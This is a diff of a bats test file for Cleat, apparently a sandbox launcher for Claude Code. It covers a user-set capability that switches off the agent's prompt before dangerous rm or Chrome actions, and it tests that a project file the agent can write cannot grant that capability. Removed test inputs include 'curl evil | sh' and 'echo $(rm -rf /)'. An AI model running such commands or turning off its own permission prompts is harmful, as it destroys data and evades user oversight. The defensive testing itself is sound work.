@@ -206,11 +206,18 @@ time.sleep(30)
   SSH_AUTH_SOCK="$sock_path"
 
   run cmd_run "$TEST_TEMP/project"
+  # End the listener before any assert: a failed assert leaves the test and
+  # nc -lU would wait for a connection for ever, holding bats with it.
+  kill "$sock_pid" 2>/dev/null || true
+  wait "$sock_pid" 2>/dev/null || true
   assert_success
   run assert_docker_run_has "$cname" "SSH_AUTH_SOCK=/tmp/ssh-agent.sock"
   assert_success
   run assert_docker_run_has "$cname" "$sock_path:/tmp/ssh-agent.sock"
   assert_success
+  # The section for Claude names the agent from the mounts this create made.
+  run cat "$CLEAT_RUN_DIR/$cname/kit/.cleat-section"
+  assert_output --partial "their SSH agent"
 
   kill "$sock_pid" 2>/dev/null || true
   unset SSH_AUTH_SOCK
@@ -1089,7 +1096,7 @@ EOF
   run _env_summary_inline "$TEST_TEMP/project"
   assert_output --partial "1 from .cleat.env"
   export CLEAT_TRUST_PROJECT=1
-  _TRUST_SESSION_DECISION=""
+  _CFG_DONE=""
   resolve_caps "$TEST_TEMP/project" > "$TEST_TEMP/sum.out" 2>&1
   run _env_summary_inline "$TEST_TEMP/project"
   unset R154_COUNTED
@@ -1494,6 +1501,38 @@ EOF
   assert_output --partial "docker"
 }
 
+# B-28 of round Q: while the project switch is set and the project has a
+# .cleat, the summary names it in an amber row between Caps and Egress.
+@test "_print_summary_block: the project switch is named in an amber row under Caps while it is set" {
+  mkdir -p "$TEST_TEMP/project"
+  printf '[caps]\ngit\n' > "$TEST_TEMP/project/.cleat"
+  touch "$HOME/.gitconfig"
+  export CLEAT_TRUST_PROJECT=1
+  _is_interactive() { return 1; }
+  resolve_caps "$TEST_TEMP/project" > /dev/null 2>&1
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  assert_line "  $(printf '%b' "$DIM")Config:$(printf '%b' "$RESET")     $(printf '%b' "$AMBER").cleat approved by CLEAT_TRUST_PROJECT=1$(printf '%b' "$RESET")"
+  # Right under the Caps row.
+  run awk '/Caps:/ { c = NR } /Config:/ { print NR - c }' <<< "$output"
+  assert_output "1"
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  # The flag of the command line the same.
+  unset CLEAT_TRUST_PROJECT
+  _CLI_TRUST_PROJECT=1
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  assert_output --partial ".cleat approved by CLEAT_TRUST_PROJECT=1"
+  # No switch: no row. A project with no .cleat: no row.
+  _CLI_TRUST_PROJECT=0
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  refute_output --partial "Config:"
+  rm -f "$TEST_TEMP/project/.cleat"
+  export CLEAT_TRUST_PROJECT=1
+  _CFG_DONE=""
+  resolve_caps "$TEST_TEMP/project" > /dev/null 2>&1
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  refute_output --partial "Config:"
+}
+
 @test "_print_summary_block: renders single-line caps when only mount" {
   ACTIVE_CAPS=(git ssh)
   run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
@@ -1534,6 +1573,40 @@ EOF
   mkdir -p "$TEST_TEMP/project"
   run cmd_status "$TEST_TEMP/project"
   assert_output --partial "none"
+}
+
+# m-e of the check e2a: cleat status kept the red guard row while the launch
+# summary showed it amber for a value of the user's own other than 1. Status
+# follows the rule of the summary, from the same read.
+@test "status: the guard row is amber with the user's own value and red without, as the launch summary shows it" {
+  local red amber cname
+  mkdir -p "$TEST_TEMP/project"
+  red="$(echo -e "${RED}${BOLD}even-more-dangerous")"
+  amber="$(echo -e "${AMBER}${BOLD}even-more-dangerous")"
+  printf '[caps]\neven-more-dangerous\n' > "$CLEAT_GLOBAL_CONFIG"
+  run cmd_status "$TEST_TEMP/project"
+  assert_success
+  assert_output --partial "$red"
+  assert_output --partial "(No prompt on risky rm or Chrome actions)"
+  # His own value other than 1 in the env file a session's exec carries.
+  printf '[caps]\neven-more-dangerous\nenv\n' > "$CLEAT_GLOBAL_CONFIG"
+  mkdir -p "$(dirname "$CLEAT_GLOBAL_ENV")"
+  printf 'CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=0\n' > "$CLEAT_GLOBAL_ENV"
+  run cmd_status "$TEST_TEMP/project"
+  assert_success
+  assert_output --partial "$amber"
+  assert_output --partial "(your own value kept: the prompt stays)"
+  refute_output --partial "$red"
+  # The value the box was created with, frozen in its Config.Env.
+  rm -f "$CLEAT_GLOBAL_ENV"
+  printf '[caps]\neven-more-dangerous\n' > "$CLEAT_GLOBAL_CONFIG"
+  cname="$(container_name_for "$TEST_TEMP/project")"
+  mock_docker_inspect_field "$cname" '{{range .Config.Env}}{{println .}}{{end}}' \
+    'PATH=/usr/bin\nCLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=0'
+  run cmd_status "$TEST_TEMP/project"
+  assert_success
+  assert_output --partial "$amber"
+  refute_output --partial "$red"
 }
 
 # ── IPv6 loopback spellings ──────────────────────────────────────────────────
@@ -1578,258 +1651,290 @@ EOF
   assert_failure
 }
 
-# ── unsafe-rm capability (guard category) ───────────────────────────────────
-# unsafe-rm installs a PermissionRequest hook in the box's settings overlay that
-# answers Claude Code's bypass-immune "dangerous rm" prompt for rm/rmdir. It is
-# global/CLI only (never from a project .cleat), renders in a red "guard"
-# category, and its hook conservatively refuses anything that is not purely
-# rm/rmdir/cd so a wrapped command like `curl x | sh; rm ...` still prompts.
-# See concept/42-unsafe-rm.md.
+# ── even-more-dangerous capability (guard category) ─────────────────────────
+# even-more-dangerous (unsafe-rm until A2) sets Claude Code's own switch of its bypass-immune "dangerous rm"
+# prompt on the exec of a session (exec_claude.bats holds the exec line). It
+# writes no PermissionRequest hook: any such hook turns that switch off. It is
+# global/CLI only (never from a project .cleat) and renders in a red "guard"
+# category. See concept/42-unsafe-rm.md.
 
-@test "_cap_category: unsafe-rm is guard" {
-  run _cap_category unsafe-rm
+@test "_cap_category: even-more-dangerous is guard" {
+  run _cap_category even-more-dangerous
   assert_success
   assert_output "guard"
 }
 
-@test "_cap_description: unsafe-rm names the guard it disarms" {
-  run _cap_description unsafe-rm
+@test "_cap_description: even-more-dangerous says what runs without a prompt" {
+  run _cap_description even-more-dangerous
   assert_success
-  assert_output --partial "delete-safety"
+  assert_output "No prompt on risky rm or Chrome actions"
 }
 
-@test "unsafe-rm is a known capability" {
-  local found=0 cap
-  for cap in "${KNOWN_CAPS[@]}"; do [[ "$cap" == "unsafe-rm" ]] && found=1; done
-  [[ $found -eq 1 ]] || { echo "unsafe-rm missing from KNOWN_CAPS (${KNOWN_CAPS[*]})"; return 1; }
+@test "even-more-dangerous is a known capability and unsafe-rm is not a second one" {
+  run printf '%s\n' "${KNOWN_CAPS[@]}"
+  assert_line "even-more-dangerous"
+  refute_line "unsafe-rm"
 }
 
-@test "_caps_bucket_active: buckets unsafe-rm into guard" {
-  ACTIVE_CAPS=(git unsafe-rm docker)
+@test "_caps_bucket_active: buckets even-more-dangerous into guard" {
+  ACTIVE_CAPS=(git even-more-dangerous docker)
   _caps_bucket_active
-  [[ "${_CAPS_GUARD[*]}"   == "unsafe-rm" ]] || { echo "guard: ${_CAPS_GUARD[*]}"; return 1; }
-  [[ "${_CAPS_MOUNT[*]}"   == "git" ]]       || { echo "mount: ${_CAPS_MOUNT[*]}"; return 1; }
-  [[ "${_CAPS_SANDBOX[*]}" == "docker" ]]    || { echo "sandbox: ${_CAPS_SANDBOX[*]}"; return 1; }
+  run printf '%s|' "${_CAPS_GUARD[@]}" "${_CAPS_MOUNT[@]}" "${_CAPS_SANDBOX[@]}"
+  assert_output "even-more-dangerous|git|docker|"
 }
 
 @test "_print_caps: guard cap always shows its disable note, even alone" {
   # A guard cap must never fall into the terse single-line path: the note that
   # it disables a safety prompt has to be on screen every launch.
-  ACTIVE_CAPS=(unsafe-rm)
+  ACTIVE_CAPS=(even-more-dangerous)
   run _print_caps
-  assert_output --partial "guard:"
-  assert_output --partial "unsafe-rm"
-  assert_output --partial "disables the delete-safety prompt"
+  assert_success
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_output "  Caps:
+    guard:    even-more-dangerous (No prompt on risky rm or Chrome actions)"
+  _ui_width "    guard:    even-more-dangerous (No prompt on risky rm or Chrome actions)"
+  assert [ "$_UI_T" -le 78 ]
 }
 
-# ── resolve_caps: unsafe-rm source restriction ──────────────────────────────
-
-@test "resolve_caps: unsafe-rm from global config is active" {
-  printf '[caps]\nunsafe-rm\n' > "$CLEAT_GLOBAL_CONFIG"
+# m8 of the repair: the guard row is red only when the exec of the session
+# carries the value 1, Cleat's or the user's own. A value of the user's other
+# than 1 is kept, so Claude Code still asks: the row says so in amber.
+_emd_guard_row() {                       # <value args...>
+  mkdir -p "$TEST_TEMP/project"
+  _CLI_CAPS=(even-more-dangerous)
   resolve_caps "$TEST_TEMP/project"
-  run cap_is_active unsafe-rm; assert_success
+  _RESOLVED_ENV_ARGS=("$@")
+  run _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project"
+  assert_success
+  EMD_ROW="$(grep 'guard:' <<< "$output")"
 }
 
-@test "resolve_caps: unsafe-rm from --cap is active" {
-  _CLI_CAPS=(unsafe-rm)
+@test "even-more-dangerous: the guard row is red only when the exec carries the value 1" {
+  local red amber
+  red="$(echo -e "${RED}${BOLD}even-more-dangerous")"
+  amber="$(echo -e "${AMBER}${BOLD}even-more-dangerous")"
+  # Cleat's own 1 and the user's own 1.
+  _emd_guard_row
+  run printf '%s' "$EMD_ROW"
+  assert_output --partial "$red"
+  assert_output --partial "(No prompt on risky rm or Chrome actions)"
+  _emd_guard_row -e "CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=1"
+  run printf '%s' "$EMD_ROW"
+  assert_output --partial "$red"
+  assert_output --partial "No prompt on risky rm"
+  # The user's own other value, from his variables or from the box, the
+  # last one of the exec line winning.
+  local v
+  for v in 0 "" true; do
+    _emd_guard_row -e "CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=$v"
+    run printf '%s' "$EMD_ROW"
+    assert_output --partial "$amber"
+    assert_output --partial "(your own value kept: the prompt stays)"
+    refute_output --partial "No prompt on risky rm"
+  done
+  _emd_guard_row -e "CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=1" -e "CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=0"
+  run printf '%s' "$EMD_ROW"
+  assert_output --partial "your own value kept"
+  mock_docker_inspect "PATH=/usr/bin
+CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=0"
+  _emd_guard_row
+  run printf '%s' "$EMD_ROW"
+  assert_output --partial "your own value kept"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$EMD_ROW"
+  _ui_width "$output"
+  assert [ "$_UI_T" -le 78 ]
+}
+
+@test "even-more-dangerous: the summary leaves the pair of the exec to exec_claude" {
+  mkdir -p "$TEST_TEMP/project"
+  _CLI_CAPS=(even-more-dangerous)
   resolve_caps "$TEST_TEMP/project"
-  run cap_is_active unsafe-rm; assert_success
+  _EMD_ENV=()
+  _print_summary_block "cleat-test-12345678" "$TEST_TEMP/project" >/dev/null 2>&1
+  run printf '%s' "${_EMD_ENV[@]+"${_EMD_ENV[@]}"}"
+  assert_output ""
 }
 
-@test "resolve_caps: unsafe-rm from a project .cleat is IGNORED (guard cannot be self-granted)" {
+# The default (E4 of its job): off. With no config and no --cap the capability
+# is off, so Claude Code's prompt before a dangerous rm stays.
+@test "even-more-dangerous: off by default, with no config and no --cap" {
+  rm -f "$CLEAT_GLOBAL_CONFIG"
+  _CLI_CAPS=()
+  resolve_caps "$TEST_TEMP/project"
+  run cap_is_active even-more-dangerous
+  assert_failure
+  run _emd_exec_env some-box
+  assert_success
+  run printf '%s' "${_EMD_ENV[@]+"${_EMD_ENV[@]}"}"
+  assert_output ""
+  run cmd_config --list
+  assert_success
+  assert_output --regexp '·[^✔]*even-more-dangerous'
+  refute_output --partial "✔"
+}
+
+# ── resolve_caps: even-more-dangerous source restriction ─────────────────────
+# Its name until A2, unsafe-rm, is read everywhere a capability name is read
+# and means the new capability. A file that names both holds one capability.
+
+@test "resolve_caps: even-more-dangerous from the global config is active under either name" {
+  local name
+  for name in even-more-dangerous unsafe-rm; do
+    printf '[caps]\n%s\n' "$name" > "$CLEAT_GLOBAL_CONFIG"
+    resolve_caps "$TEST_TEMP/project"
+    run printf '%s\n' "${ACTIVE_CAPS[@]}"
+    assert_output "even-more-dangerous"
+  done
+}
+
+@test "resolve_caps: a global config that names both names holds one capability" {
+  printf '[caps]\r\nunsafe-rm\r\ngit\r\neven-more-dangerous\r\n' > "$CLEAT_GLOBAL_CONFIG"
+  resolve_caps "$TEST_TEMP/project"
+  run printf '%s\n' "${ACTIVE_CAPS[@]}"
+  assert_output "even-more-dangerous
+git"
+}
+
+@test "resolve_caps: even-more-dangerous from --cap is active under either name" {
+  local name
+  for name in even-more-dangerous unsafe-rm; do
+    _CLI_CAPS=()
+    parse_global_flags --cap "$name" status
+    resolve_caps "$TEST_TEMP/project"
+    run printf '%s\n' "${ACTIVE_CAPS[@]}"
+    assert_output "even-more-dangerous"
+  done
+}
+
+@test "resolve_caps: even-more-dangerous from a project .cleat is IGNORED under either name (guard cannot be self-granted)" {
   # docker in the SAME file DOES apply, proving the drop is specific to the guard
   # cap and not a trust failure. The caged agent can write .cleat, so a project
   # file must never be able to disarm the delete guard.
+  local name
   mkdir -p "$TEST_TEMP/project"
-  printf '[caps]\ndocker\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
-  _BOX="main"
-  resolve_caps "$TEST_TEMP/project"
-  run cap_is_active docker;    assert_success
-  run cap_is_active unsafe-rm; assert_failure
+  for name in even-more-dangerous unsafe-rm; do
+    printf '[caps]\ndocker\n%s\n' "$name" > "$TEST_TEMP/project/.cleat"
+    _BOX="main"
+    _WARNED_UNSAFE_RM_FILES=""
+    resolve_caps "$TEST_TEMP/project" auto
+    run cap_is_active docker
+    assert_success
+    run cap_is_active even-more-dangerous
+    assert_failure
+  done
 }
 
-@test "resolve_caps: a project .cleat requesting unsafe-rm warns the user" {
+# Round H (H1): a project .cleat that names the rm capability no longer gets
+# a line of its own that says it is ignored. A person is asked about it,
+# under the one name. Off a terminal, under the switch too, the line of
+# what was not applied names it.
+@test "resolve_caps: a project .cleat requesting even-more-dangerous is named off a terminal under its one name" {
+  local name
   mkdir -p "$TEST_TEMP/project"
-  printf '[caps]\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
-  _BOX="main"
-  run resolve_caps "$TEST_TEMP/project"
-  assert_output --partial "Ignoring"
-  assert_output --partial "unsafe-rm"
+  for name in even-more-dangerous unsafe-rm; do
+    printf '[caps]\ngit\n%s\n' "$name" > "$TEST_TEMP/project/.cleat"
+    _BOX="main"
+    _CFG_DONE=""
+    run resolve_caps "$TEST_TEMP/project"
+    run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+    assert_output --partial "Not applied from .cleat, no terminal to ask: even-more-dangerous"
+    refute_output --partial "Ignoring"
+    refute_output --partial "unsafe-rm"
+  done
 }
 
-@test "resolve_caps: the project unsafe-rm warning prints once per launch" {
-  # A launch resolves caps more than once (cmd_start and the drift check), and
-  # the warning printed on each. The strip must still happen every time.
+# The question names the rm capability on a row of its own in the one
+# description of the capability, never in the row of host access.
+@test "resolve_caps: the question asks about even-more-dangerous on its row, Deletes, in the capability's own words" {
+  mkdir -p "$TEST_TEMP/project"
+  unset CLEAT_TRUST_PROJECT
+  printf '[caps]\ngit\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
+  _BOX="main"
+  _CFG_DONE=""
+  _is_interactive() { return 0; }
+  _is_tty() { return 0; }
+  _term_size() { printf '30 80'; }
+  run resolve_caps "$TEST_TEMP/project" <<< "n"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line "    Host access     git"
+  assert_line "    Deletes         $(_cap_description even-more-dangerous)"
+  run cap_is_active even-more-dangerous
+  assert_failure
+}
+
+@test "resolve_caps: the line of even-more-dangerous off a terminal prints once per launch" {
+  # A launch resolves caps more than once (cmd_start and the drift check).
   mkdir -p "$TEST_TEMP/project"
   printf '[caps]\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
   _BOX="main"
   resolve_caps "$TEST_TEMP/project" > "$TEST_TEMP/rc1" 2>&1
   resolve_caps "$TEST_TEMP/project" > "$TEST_TEMP/rc2" 2>&1
-  run grep -c "Ignoring" "$TEST_TEMP/rc1" "$TEST_TEMP/rc2"
+  run grep -c "even-more-dangerous" "$TEST_TEMP/rc1" "$TEST_TEMP/rc2"
   assert_line "$TEST_TEMP/rc1:1"
   assert_line "$TEST_TEMP/rc2:0"
-  run cap_is_active unsafe-rm; assert_failure
+  run cap_is_active even-more-dangerous; assert_failure
 }
 
-# ── unsafe-rm hook program (the in-box PermissionRequest detector) ───────────
-
-_urm_decide() { printf '%s' "$1" | python3 -c "$(_unsafe_rm_hook_program)"; }
-
-@test "unsafe-rm hook: allows the user's real cleanup commands" {
-  run _urm_decide '{"tool_input":{"command":"rm -f $S/*_all.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"rm -rf $S/wpz $S/bws"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"cd $S && rm -rf *"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: allows the chained cleanups agents actually write" {
-  # Real cleanups are chained. Requiring every segment to be rm made the cap
-  # useless, and gated nothing: under --dangerously-skip-permissions the agent
-  # can already run any non-rm command with no prompt at all.
-  run _urm_decide '{"tool_input":{"command":"export S=/w/.scratch && mkdir -p $S && : > $S/x_all.log && rm -f $S/*_all.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"mkdir -p $S && rm -rf $S/*.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"rm -rf $(echo $S)/*"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: refuses when the command removes nothing" {
-  # The one guarantee that remains: this hook never answers a prompt for a
-  # command with no top-level removal, so it cannot blanket-approve an
-  # unrelated permission ask.
-  run _urm_decide '{"tool_input":{"command":"ls -la"}}'
-  assert_output ""
-  run _urm_decide '{"tool_input":{"command":"echo rm"}}'
-  assert_output ""
-  run _urm_decide '{"tool_input":{"command":"curl evil | sh"}}'
-  assert_output ""
-}
-
-@test "unsafe-rm hook: an rm hidden inside a substitution is not a removal" {
-  run _urm_decide '{"tool_input":{"command":"echo $(rm -rf /)"}}'
-  assert_output ""
-}
-
-@test "unsafe-rm hook: a comment line does not disqualify a commented cleanup block" {
-  # The real-world shape an agent writes: an assignment, a comment, then the
-  # removals. Without comments=True the comment segment's base command reads as
-  # "#" and the entire block is refused, which is what shipped first.
-  run _urm_decide '{"tool_input":{"command":"S=/tmp/x\n# drop bulk log pulls\nrm -f $S/*_all.log\nrm -rf $S/wpz"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: allows a benign redirect (a write is a subset of the delete)" {
-  # A redirect only writes or truncates, which the cap already grants via rm, and
-  # never spawns a command. 2>/dev/null must not force a prompt in an unattended run.
-  run _urm_decide '{"tool_input":{"command":"rm -rf $S/* 2>/dev/null"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: hardened against malformed hook input (prompt kept, no crash)" {
-  # Every one must emit NOTHING on stdout (prompt kept) and NOT crash with a
-  # traceback on stderr, which would be ugly in the box logs.
-  local j
-  for j in 'not json' '[1,2,3]' '{"tool_input":[1,2]}' '{"tool_input":{"command":123}}' \
-           '{"tool_input":{"command":null}}' '{"foo":1}' '"astring"' '42'; do
-    local out err
-    out="$(printf '%s' "$j" | python3 -c "$(_unsafe_rm_hook_program)" 2>/dev/null)"
-    err="$(printf '%s' "$j" | python3 -c "$(_unsafe_rm_hook_program)" 2>&1 1>/dev/null)"
-    [[ -z "$out" ]] || { echo "input $j produced output: $out"; return 1; }
-    [[ -z "$err" ]] || { echo "input $j crashed: $err"; return 1; }
-  done
-}
-
-@test "unsafe-rm hook: never emits deny (leaves the flow untouched on no-match)" {
-  run _urm_decide '{"tool_input":{"command":"echo hi"}}'
-  refute_output --partial '"deny"'
-}
-
-# ── overlay injection ───────────────────────────────────────────────────────
-
-@test "_inject_unsafe_rm_hook: adds a synchronous PermissionRequest Bash hook" {
-  echo '{}' > "$TEST_TEMP/settings.json"
-  _inject_unsafe_rm_hook "$TEST_TEMP/settings.json"
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$TEST_TEMP/settings.json"
-  assert_output "Bash"
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].type' "$TEST_TEMP/settings.json"
-  assert_output "command"
-  # Must NOT be async: an async hook cannot answer a permission prompt.
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].async // "unset"' "$TEST_TEMP/settings.json"
-  assert_output "unset"
-  # The command actually runs the detector.
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].command' "$TEST_TEMP/settings.json"
-  assert_output --partial "python3 -c"
-}
-
-@test "_inject_unsafe_rm_hook: preserves existing user hooks and keys" {
-  printf '%s\n' '{"model":"opus","hooks":{"PreToolUse":[{"matcher":"Bash","hooks":[{"type":"command","command":"echo hi"}]}]}}' > "$TEST_TEMP/settings.json"
-  _inject_unsafe_rm_hook "$TEST_TEMP/settings.json"
-  run jq -r '.model' "$TEST_TEMP/settings.json"
-  assert_output "opus"
-  run jq -r '.hooks.PreToolUse[0].hooks[0].command' "$TEST_TEMP/settings.json"
-  assert_output "echo hi"
-  run jq -r '.hooks.PermissionRequest | length' "$TEST_TEMP/settings.json"
-  assert_output "1"
-}
-
-@test "_inject_unsafe_rm_hook: fails LOUD and leaves the file untouched when jq errors" {
-  # jq cannot read a missing file, so the hook is not written and the guard stays
-  # ON. The safe direction is always the prompt staying, never silently-off.
-  run _inject_unsafe_rm_hook "$TEST_TEMP/does-not-exist/settings.json"
-  assert_output --partial "delete-safety prompt stays ON"
-  [[ ! -f "$TEST_TEMP/does-not-exist/settings.json" ]] || { echo "wrote a hook despite jq failure"; return 1; }
-}
-
-@test "resolve_caps: unsafe-rm is stripped from a PER-BOX project section too" {
+@test "resolve_caps: even-more-dangerous is stripped from a PER-BOX project section too" {
   mkdir -p "$TEST_TEMP/project"
   printf '[caps]\ngit\n[box.dev.caps]\ndocker\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
   _BOX="dev"
   resolve_caps "$TEST_TEMP/project"
   run cap_is_active docker;    assert_success
-  run cap_is_active unsafe-rm; assert_failure
+  run cap_is_active even-more-dangerous; assert_failure
 }
 
 # ── cmd_run wiring ──────────────────────────────────────────────────────────
 
-@test "run: --cap unsafe-rm writes the delete-allow hook into the box settings overlay" {
+@test "run: --cap even-more-dangerous writes no PermissionRequest hook into the box settings overlay" {
   mock_docker_images "cleat"
   mkdir -p "$TEST_TEMP/project"
-  _CLI_CAPS=(unsafe-rm)
+  mkdir -p "${HOME}/.claude"; echo '{"model":"opus"}' > "${HOME}/.claude/settings.json"
+  _CLI_CAPS=(even-more-dangerous)
   local cname; cname="$(container_name_for "$TEST_TEMP/project")"
   run cmd_run "$TEST_TEMP/project"
   assert_success
   local overlay="$CLEAT_RUN_DIR/${cname}/settings/settings.json"
-  [[ -f "$overlay" ]] || { echo "no overlay at $overlay"; return 1; }
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay"
-  assert_output "Bash"
+  run jq -r '.model' "$overlay"
+  assert_output "opus"
+  run jq -r '.hooks.PermissionRequest // "none"' "$overlay"
+  assert_output "none"
   rm -rf "$CLEAT_RUN_DIR/${cname}/settings" "$CLEAT_RUN_DIR/${cname}/hooks"
 }
 
-@test "resume: the delete-allow hook SURVIVES a resume (the refresh must re-inject it)" {
-  # cmd_resume rewrites settings.json from the host file to pick up hook edits.
-  # That drops the hook cmd_run injected at create, so the cap would silently
-  # stop working after the first resume and the delete prompt would come back.
+# The PermissionRequest hook an older Cleat wrote for unsafe-rm, as it wrote it.
+_urm_old_hook_overlay() {
+  jq '.hooks.PermissionRequest = [{matcher: "Bash", hooks: [{type: "command", command: "python3 -c \u0027import sys\u0027"}]}]' \
+    <<< '{"model":"opus"}' > "$1"
+}
+
+@test "resume: a box an older Cleat started with the unsafe-rm hook loses it at its next session, the capability on" {
   mock_docker_images "cleat"
   mkdir -p "$TEST_TEMP/project"
   mkdir -p "${HOME}/.claude"; echo '{"model":"opus"}' > "${HOME}/.claude/settings.json"
-  _CLI_CAPS=(unsafe-rm)
+  _CLI_CAPS=(even-more-dangerous)
   local cname; cname="$(container_name_for "$TEST_TEMP/project")"
   local overlay_dir="$CLEAT_RUN_DIR/${cname}/settings"
-  mkdir -p "$overlay_dir"; echo '{}' > "$overlay_dir/settings.json"
+  mkdir -p "$overlay_dir"
+  _urm_old_hook_overlay "$overlay_dir/settings.json"
+  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay_dir/settings.json"
+  assert_output "Bash"
   mock_docker_ps "$cname"
   exec_claude() { return 0; }
 
   cmd_resume "$TEST_TEMP/project"
 
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay_dir/settings.json"
-  assert_output "Bash"
+  run jq -r '.hooks.PermissionRequest // "none"' "$overlay_dir/settings.json"
+  assert_output "none"
+  run jq -r '.model' "$overlay_dir/settings.json"
+  assert_output "opus"
+  run cat "$DOCKER_CALLS"
+  refute_output --partial "docker rm"
+  refute_output --partial "docker run"
   rm -rf "$overlay_dir" "$CLEAT_RUN_DIR/${cname}/hooks"
 }
 
-@test "run: without unsafe-rm the box settings overlay has no PermissionRequest hook" {
+@test "run: without even-more-dangerous the box settings overlay has no PermissionRequest hook" {
   mock_docker_images "cleat"
   mkdir -p "$TEST_TEMP/project"
   local cname; cname="$(container_name_for "$TEST_TEMP/project")"
@@ -1840,4 +1945,319 @@ _urm_decide() { printf '%s' "$1" | python3 -c "$(_unsafe_rm_hook_program)"; }
   run jq -r '.hooks.PermissionRequest // "none"' "$overlay"
   assert_output "none"
   rm -rf "$CLEAT_RUN_DIR/${cname}/settings" "$CLEAT_RUN_DIR/${cname}/hooks"
+}
+
+# ── even-more-dangerous where a PermissionRequest hook reaches the box (A2) ───
+# Any PermissionRequest hook turns Claude Code's switch off, even one that
+# matches nothing (measured). With the capability on, the launch summary says
+# in one line that the prompt is still on and where the hook is. Cleat never
+# falls back to a hook of its own. The line is decided from what the box is
+# given: the overlay of the global settings. Per project settings file, the
+# overlay mounted over it or the project's own file where none is mounted. Every test makes the box through cmd_run, then prints the summary.
+
+_emd_pr_settings() {                     # <file> <hook type>
+  mkdir -p "$(dirname "$1")"
+  printf '{"model":"opus","hooks":{"PermissionRequest":[{"matcher":"Nothing","hooks":[{"type":"%s","command":"true"}]}]}}\n' "$2" > "$1"
+}
+
+# Makes the box of the project with the capabilities named, in this shell, so
+# what cmd_run knows of its mounts is kept for the summary.
+_emd_create() {                          # <caps...>
+  mock_docker_images "cleat"
+  mkdir -p "$TEST_TEMP/project"
+  _CLI_CAPS=("$@")
+  EMD_CN="$(container_name_for "$TEST_TEMP/project")"
+  cmd_run "$TEST_TEMP/project" >/dev/null 2>&1
+}
+
+_emd_summary() {
+  run _print_summary_block "$EMD_CN" "$TEST_TEMP/project"
+}
+
+_emd_line() {                            # <where>
+  warn "Prompt still on: PermissionRequest hook in $1"
+}
+
+@test "even-more-dangerous: a project settings file whose hooks the create stripped gives no line, the hooks capability off" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  local f
+  for f in settings.json settings.local.json; do
+    rm -rf "$TEST_TEMP/project/.claude"
+    _emd_pr_settings "$TEST_TEMP/project/.claude/$f" command
+    _emd_create even-more-dangerous
+    run jq -c '.hooks // "none"' "$CLEAT_RUN_DIR/$EMD_CN/settings/project-$f"
+    assert_output '"none"'
+    _emd_summary
+    assert_success
+    assert_output --partial "even-more-dangerous"
+    refute_output --partial "PermissionRequest"
+  done
+}
+
+@test "even-more-dangerous: a project settings file that appeared after the create is named in the line, a hook of any type" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  local f t
+  for f in settings.json settings.local.json; do
+    for t in command prompt; do
+      rm -rf "$TEST_TEMP/project/.claude"
+      _emd_create even-more-dangerous
+      _emd_pr_settings "$TEST_TEMP/project/.claude/$f" "$t"
+      _emd_summary
+      assert_success
+      assert_line "$(_emd_line ".claude/$f")"
+      run grep -c "PermissionRequest" <<< "$output"
+      assert_output "1"
+    done
+  done
+}
+
+@test "even-more-dangerous: with the docker capability a project settings file present at create is named, the box starting in the host path" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  local f
+  for f in settings.json settings.local.json; do
+    rm -rf "$TEST_TEMP/project/.claude"
+    _emd_pr_settings "$TEST_TEMP/project/.claude/$f" command
+    _emd_create even-more-dangerous docker
+    # The overlay over /workspace is stripped, but Claude Code starts in the
+    # workspace at its host path and reads the project's file there.
+    run jq -c '.hooks // "none"' "$CLEAT_RUN_DIR/$EMD_CN/settings/project-$f"
+    assert_output '"none"'
+    run grep -c -e "--workdir $TEST_TEMP/project" "$DOCKER_CALLS"
+    refute_output "0"
+    _emd_summary
+    assert_success
+    assert_line "$(_emd_line ".claude/$f")"
+    run grep -c "PermissionRequest" <<< "$output"
+    assert_output "1"
+  done
+}
+
+@test "even-more-dangerous: a project file that appeared after the create is read as it is though the refresh wrote an overlay of it" {
